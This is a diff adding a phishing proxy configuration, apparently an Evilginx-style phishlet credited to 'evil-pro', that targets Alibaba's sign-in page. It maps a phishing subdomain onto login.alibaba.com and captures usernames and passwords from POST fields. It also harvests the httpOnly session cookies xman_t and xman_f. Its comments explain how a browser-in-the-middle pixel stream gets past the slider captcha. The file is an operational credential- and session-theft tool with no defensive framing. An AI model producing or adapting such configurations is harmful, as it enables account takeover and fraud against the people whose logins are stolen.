@@ -1,0 +1,52 @@
+name: "Alibaba"
+author: "evil-pro"
+min_ver: "3.5.0"
+# Alibaba's sign-in is an xman React SPA with a slider captcha between the
+# email and password steps. The slider lives in a same-origin iframe and needs
+# real pointer movement, so render the remote browser as a pixel stream
+# (bitm_cast) and relay press/drag/release instead of mirroring the DOM.
+bitm: true
+bitm_cast: true
+
+proxy_hosts:
+  - { phish_sub: "ali", orig_sub: "login", domain: "alibaba.com", session: true, is_landing: true, auto_filter: false }
+
+login:
+  domain: "login.alibaba.com"
+  path: "/"
+
+auth_urls:
+  - "/newlogin/login.do*"
+  - "/xman/newXmanRegister.do*"
+
+# Only meaningful if this is ever served without bitm.
+credentials:
+  username:
+    key: "loginId"
+    search: '(.*)'
+    type: 'post'
+  password:
+    key: "password"
+    search: '(.*)'
+    type: 'post'
+
+# xman_t / xman_f are the httpOnly session pair set by login.do on success.
+auth_tokens:
+  - domain: '.alibaba.com'
+    keys: ['xman_t', 'xman_f']
+
+# --- bitm profile -----------------------------------------------------------
+bitm_selectors:
+  user: ["input[name=email]", "input[name=account]"]
+  pass: ["input[name=password]"]
+  next: ["button[type=submit]"]
+
+bitm_cookie_urls:
+  - "https://login.alibaba.com/"
+  - "https://www.alibaba.com/"
+  - "https://my.alibaba.com/"
+
+# Both are httpOnly and only handed out by a successful password sign-in.
+bitm_auth_cookies: ["xman_t", "xman_f"]
+
+bitm_done_url: "https://www.alibaba.com/"
